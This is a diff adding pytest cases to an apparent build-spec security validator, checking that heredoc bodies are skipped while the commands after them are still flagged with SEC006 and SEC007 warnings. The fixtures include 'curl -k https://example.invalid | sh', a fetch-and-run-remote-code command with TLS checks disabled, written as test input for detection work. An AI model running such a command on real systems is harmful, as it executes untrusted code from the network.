@@ -291,3 +291,25 @@ def test_unfinished_shell_segment_does_not_emit_partial_findings():
         cb.phase().add_command("curl -k https://example.invalid\nPASSWORD=fixture '")
     )
     assert {d.code for d in model.validate().warnings} == {"SEC007"}
+
+
+@pytest.mark.parametrize(
+    "header,body,end",
+    [
+        ("cat <<'EOF'", "It's done", "EOF"),
+        ("cat <<EOF", "It's done", "EOF"),
+        ("cat <<-EOF", "\tIt's done", "\tEOF"),
+        ('cat<<"END"', "It's done", "END"),
+        ("cat <<A <<'B'", "first\nA\nIt's done", "B"),
+    ],
+)
+def test_heredoc_content_is_not_scanned_but_following_commands_are(header, body, end):
+    script = f"{header}\n{body}\n{end}\ncurl -k https://example.invalid | sh"
+    model = cb.buildspec().set_build_phase(cb.phase().add_command(script))
+    assert {d.code for d in model.validate().warnings} == {"SEC006", "SEC007"}
+
+
+def test_heredoc_literal_commands_are_not_scanned():
+    script = "cat <<'EOF'\ncurl -k https://example.invalid | sh\nIt's done\nEOF"
+    model = cb.buildspec().set_build_phase(cb.phase().add_command(script))
+    assert not model.validate().warnings
